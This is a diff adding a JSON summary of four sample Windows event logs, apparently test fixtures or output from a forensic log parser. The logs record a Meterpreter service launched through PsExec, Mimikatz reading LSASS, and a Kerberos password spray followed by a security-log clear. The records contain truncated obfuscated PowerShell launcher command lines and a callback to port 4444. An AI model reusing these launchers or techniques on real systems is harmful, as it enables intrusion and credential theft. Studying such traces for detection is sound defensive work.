@@ -1,0 +1,462 @@
+[
+  {
+    "file": "LM_sysmon_psexec_smb_meterpreter.evtx",
+    "total_records": 10,
+    "unparsed_records": 0,
+    "channels": {
+      "Microsoft-Windows-Sysmon/Operational": 10
+    },
+    "event_ids": {
+      "13": 3,
+      "1": 3,
+      "3": 2,
+      "18": 1,
+      "10": 1
+    },
+    "computers": {
+      "IEWIN7": 10
+    },
+    "first_event_utc": "2019-04-30 20:26:51.793589+00:00",
+    "last_event_utc": "2019-04-30 20:26:54.152962+00:00",
+    "kerberos": [],
+    "failed_logons": [],
+    "log_cleared": [],
+    "process_create": [
+      {
+        "time_utc": "2019-04-30 20:26:52.090464+00:00",
+        "image": "C:\\Windows\\System32\\cmd.exe",
+        "command_line": "C:\\Windows\\system32\\cmd.exe /b /c start /b /min powershell.exe -nop -w hidden -noni -c \"if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\\syswow64\\WindowsPowerShell\\v1.0\\powershell.exe'};$s=New-Object System.Diagnostics.Pro... [2438 chars total]",
+        "parent_image": "C:\\Windows\\System32\\services.exe"
+      },
+      {
+        "time_utc": "2019-04-30 20:26:52.106089+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "powershell.exe -nop -w hidden -noni -c \"if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\\syswow64\\WindowsPowerShell\\v1.0\\powershell.exe'};$s=New-Object System.Diagnostics.ProcessStartInfo;$s.FileName=$b;$s.Arguments='-noni... [2390 chars total]",
+        "parent_image": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "time_utc": "2019-04-30 20:26:52.356089+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "\"powershell.exe\" -noni -nop -w hidden -c &([scriptblock]::create((New-Object IO.StreamReader(New-Object IO.Compression.GzipStream((New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sIAIuvyFwCA7VW+2/aSBD+OZH6P1gVErZCMA60aSJVujVPE5xA... [2018 chars total]",
+        "parent_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      }
+    ],
+    "image_load": [],
+    "network_connect": [
+      {
+        "time_utc": "2019-04-30 20:26:53.152962+00:00",
+        "image": "System",
+        "dest_ip": "10.0.2.19",
+        "dest_hostname": "",
+        "dest_port": "33801"
+      },
+      {
+        "time_utc": "2019-04-30 20:26:54.152962+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "dest_ip": "10.0.2.19",
+        "dest_hostname": "",
+        "dest_port": "4444"
+      }
+    ],
+    "process_access": [
+      {
+        "time_utc": "2019-04-30 20:26:52.371714+00:00",
+        "source_image": "50\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "target_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "granted_access": "0x001fffff",
+        "call_trace": "C:\\Windows\\SYSTEM32\\ntdll.dll+4534c|C:\\Windows\\system32\\kernel32.dll+5112b|C:\\Windows\\system32\\kernel32.dll+2079|C:\\Wind... [1607 chars total]"
+      }
+    ],
+    "file_create": [],
+    "registry_set": [
+      {
+        "time_utc": "2019-04-30 20:26:51.949839+00:00",
+        "image": "C:\\Windows\\system32\\services.exe",
+        "target_object": "HKLM\\System\\CurrentControlSet\\services\\hello\\Start",
+        "details": "DWORD (0x00000003)"
+      },
+      {
+        "time_utc": "2019-04-30 20:26:51.981089+00:00",
+        "image": "C:\\Windows\\system32\\services.exe",
+        "target_object": "HKLM\\System\\CurrentControlSet\\services\\hello\\ImagePath",
+        "details": "%%COMSPEC%% /b /c start /b /min powershell.exe -nop -w hidden -noni -c \"if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\\syswow64\\WindowsPowerShell\\v1.0\\powershell.exe'};$s=New-Objec... [2422 chars total]"
+      },
+      {
+        "time_utc": "2019-04-30 20:26:53.199839+00:00",
+        "image": "C:\\Windows\\system32\\services.exe",
+        "target_object": "HKLM\\System\\CurrentControlSet\\services\\hello\\Start",
+        "details": "DWORD (0x00000004)"
+      }
+    ],
+    "pipes": [
+      {
+        "time_utc": "2019-04-30 20:26:51.793589+00:00",
+        "event_id": "18",
+        "pipe_name": "\\ntsvcs",
+        "image": "System"
+      }
+    ]
+  },
+  {
+    "file": "babyshark_mimikatz_powershell.evtx",
+    "total_records": 33,
+    "unparsed_records": 0,
+    "channels": {
+      "Microsoft-Windows-Sysmon/Operational": 33
+    },
+    "event_ids": {
+      "7": 11,
+      "1": 7,
+      "12": 4,
+      "11": 3,
+      "16": 2,
+      "5": 2,
+      "10": 2,
+      "4": 1,
+      "3": 1
+    },
+    "computers": {
+      "IEWIN7": 33
+    },
+    "first_event_utc": "2019-04-18 16:55:37.014980+00:00",
+    "last_event_utc": "2019-04-18 17:03:03.441978+00:00",
+    "kerberos": [],
+    "failed_logons": [],
+    "log_cleared": [],
+    "process_create": [
+      {
+        "time_utc": "2019-04-18 16:55:37.125139+00:00",
+        "image": "C:\\Windows\\Sysmon.exe",
+        "command_line": "C:\\Windows\\Sysmon.exe",
+        "parent_image": "C:\\Windows\\System32\\services.exe"
+      },
+      {
+        "time_utc": "2019-04-18 16:55:37.125139+00:00",
+        "image": "C:\\Windows\\System32\\wbem\\unsecapp.exe",
+        "command_line": "C:\\Windows\\system32\\wbem\\unsecapp.exe -Embedding",
+        "parent_image": "C:\\Windows\\System32\\svchost.exe"
+      },
+      {
+        "time_utc": "2019-04-18 16:55:44.045090+00:00",
+        "image": "C:\\Users\\IEUser\\Desktop\\Sysmon.exe",
+        "command_line": "sysmon -c sysmonconfig-18-apr-2019.xml",
+        "parent_image": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "time_utc": "2019-04-18 16:56:08.370066+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "Powershell",
+        "parent_image": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "time_utc": "2019-04-18 16:56:24.893827+00:00",
+        "image": "C:\\Windows\\System32\\whoami.exe",
+        "command_line": "\"C:\\Windows\\system32\\whoami.exe\" /user",
+        "parent_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "time_utc": "2019-04-18 16:57:04.681038+00:00",
+        "image": "C:\\Windows\\System32\\mmc.exe",
+        "command_line": "\"C:\\Windows\\system32\\mmc.exe\" \"C:\\Windows\\system32\\eventvwr.msc\"",
+        "parent_image": "C:\\Windows\\System32\\eventvwr.exe"
+      },
+      {
+        "time_utc": "2019-04-18 17:00:09.977482+00:00",
+        "image": "C:\\Windows\\System32\\whoami.exe",
+        "command_line": "\"C:\\Windows\\system32\\whoami.exe\" /user",
+        "parent_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      }
+    ],
+    "image_load": [
+      {
+        "time_utc": "2019-04-18 16:58:12.979246+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\cryptdll.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 16:58:13.389835+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\samlib.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 16:58:13.650211+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\hid.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 16:58:13.740339+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\WinSCard.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 16:58:14.871967+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\vaultcli.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:34.168541+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\cryptdll.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:34.448944+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\samlib.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:34.659248+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\hid.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:34.689291+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\WinSCard.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:35.680716+00:00",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "image_loaded": "C:\\Windows\\System32\\vaultcli.dll",
+        "signed": "true"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:49.961250+00:00",
+        "image": "C:\\Windows\\System32\\svchost.exe",
+        "image_loaded": "C:\\Windows\\System32\\wlanapi.dll",
+        "signed": "true"
+      }
+    ],
+    "network_connect": [
+      {
+        "time_utc": "2019-04-18 16:57:52.910389+00:00",
+        "image": "C:\\Windows\\System32\\mmc.exe",
+        "dest_ip": "fe80:0:0:0:80ac:4126:fa58:1b81",
+        "dest_hostname": "IEWIN7",
+        "dest_port": "135"
+      }
+    ],
+    "process_access": [
+      {
+        "time_utc": "2019-04-18 16:58:14.811880+00:00",
+        "source_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "target_image": "C:\\Windows\\system32\\lsass.exe",
+        "granted_access": "0x00001010",
+        "call_trace": "C:\\Windows\\SYSTEM32\\ntdll.dll+4595c|C:\\Windows\\system32\\KERNELBASE.dll+8185"
+      },
+      {
+        "time_utc": "2019-04-18 17:01:35.720774+00:00",
+        "source_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "target_image": "C:\\Windows\\system32\\lsass.exe",
+        "granted_access": "0x00001010",
+        "call_trace": "C:\\Windows\\SYSTEM32\\ntdll.dll+4595c|C:\\Windows\\system32\\KERNELBASE.dll+8185"
+      }
+    ],
+    "file_create": [
+      {
+        "time_utc": "2019-04-18 16:57:06.954308+00:00",
+        "image": "C:\\Windows\\system32\\svchost.exe",
+        "target_filename": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows Defender\\MP Scheduled Scan"
+      },
+      {
+        "time_utc": "2019-04-18 17:03:03.321806+00:00",
+        "image": "C:\\Windows\\Explorer.EXE",
+        "target_filename": "C:\\Users\\IEUser\\AppData\\Roaming\\Microsoft\\Windows\\Recent\\sysmon.evtx.lnk"
+      },
+      {
+        "time_utc": "2019-04-18 17:03:03.441978+00:00",
+        "image": "C:\\Windows\\Explorer.EXE",
+        "target_filename": "C:\\Users\\IEUser\\AppData\\Roaming\\Microsoft\\Windows\\Recent\\HTools (vboxsrv) (D).lnk"
+      }
+    ],
+    "registry_set": [],
+    "pipes": []
+  },
+  {
+    "file": "kerberos_pwd_spray_4771.evtx",
+    "total_records": 12,
+    "unparsed_records": 0,
+    "channels": {
+      "Security": 12
+    },
+    "event_ids": {
+      "4768": 9,
+      "4771": 2,
+      "1102": 1
+    },
+    "computers": {
+      "01566s-win16-ir.threebeesco.com": 12
+    },
+    "first_event_utc": "2020-07-22 20:29:27.321770+00:00",
+    "last_event_utc": "2020-07-22 20:29:36.437702+00:00",
+    "kerberos": [
+      {
+        "time_utc": "2020-07-22 20:29:36.414827+00:00",
+        "event_id": "4768",
+        "target_user": "HD01",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55961"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.414856+00:00",
+        "event_id": "4768",
+        "target_user": "admin",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55958"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.414928+00:00",
+        "event_id": "4768",
+        "target_user": "svc-02",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55963"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.414967+00:00",
+        "event_id": "4768",
+        "target_user": "HD02",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55962"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.414984+00:00",
+        "event_id": "4768",
+        "target_user": "svc-01",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55960"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.415049+00:00",
+        "event_id": "4768",
+        "target_user": "bob",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55957"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.415371+00:00",
+        "event_id": "4768",
+        "target_user": "admin02",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000006",
+        "status_meaning": "KDC_ERR_C_PRINCIPAL_UNKNOWN (user does not exist)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55966"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.425364+00:00",
+        "event_id": "4771",
+        "target_user": "Administrator",
+        "domain": "",
+        "status": "0x00000018",
+        "status_meaning": "KDC_ERR_PREAUTH_FAILED (wrong password)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55967"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.425838+00:00",
+        "event_id": "4771",
+        "target_user": "backdoor",
+        "domain": "",
+        "status": "0x00000018",
+        "status_meaning": "KDC_ERR_PREAUTH_FAILED (wrong password)",
+        "source_ip": "172.16.66.1",
+        "source_port": "55968"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.434698+00:00",
+        "event_id": "4768",
+        "target_user": "normal",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000000",
+        "status_meaning": "STATUS_SUCCESS",
+        "source_ip": "172.16.66.1",
+        "source_port": "55969"
+      },
+      {
+        "time_utc": "2020-07-22 20:29:36.437702+00:00",
+        "event_id": "4768",
+        "target_user": "normal",
+        "domain": "THREEBEESCO.COM",
+        "status": "0x00000000",
+        "status_meaning": "STATUS_SUCCESS",
+        "source_ip": "::ffff:172.16.66.1",
+        "source_port": "52559"
+      }
+    ],
+    "failed_logons": [],
+    "log_cleared": [
+      {
+        "time_utc": "2020-07-22 20:29:27.321770+00:00",
+        "event_id": "1102",
+        "computer": "01566s-win16-ir.threebeesco.com"
+      }
+    ],
+    "process_create": [],
+    "image_load": [],
+    "network_connect": [],
+    "process_access": [],
+    "file_create": [],
+    "registry_set": [],
+    "pipes": []
+  },
+  {
+    "file": "sysmon_10_lsass_mimikatz_sekurlsa_logonpasswords.evtx",
+    "total_records": 1,
+    "unparsed_records": 0,
+    "channels": {
+      "Microsoft-Windows-Sysmon/Operational": 1
+    },
+    "event_ids": {
+      "10": 1
+    },
+    "computers": {
+      "PC04.example.corp": 1
+    },
+    "first_event_utc": "2019-03-17 19:37:11.661928+00:00",
+    "last_event_utc": "2019-03-17 19:37:11.661928+00:00",
+    "kerberos": [],
+    "failed_logons": [],
+    "log_cleared": [],
+    "process_create": [],
+    "image_load": [],
+    "network_connect": [],
+    "process_access": [
+      {
+        "time_utc": "2019-03-17 19:37:11.661928+00:00",
+        "source_image": "C:\\Users\\IEUser\\Desktop\\mimikatz_trunk\\Win32\\mimikatz.exe",
+        "target_image": "C:\\Windows\\system32\\lsass.exe",
+        "granted_access": "0x00001010",
+        "call_trace": "C:\\Windows\\SYSTEM32\\ntdll.dll+4595c|C:\\Windows\\system32\\KERNELBASE.dll+8185|C:\\Users\\IEUser\\Desktop\\mimikatz_trunk\\Win32... [395 chars total]"
+      }
+    ],
+    "file_create": [],
+    "registry_set": [],
+    "pipes": []
+  }
+]
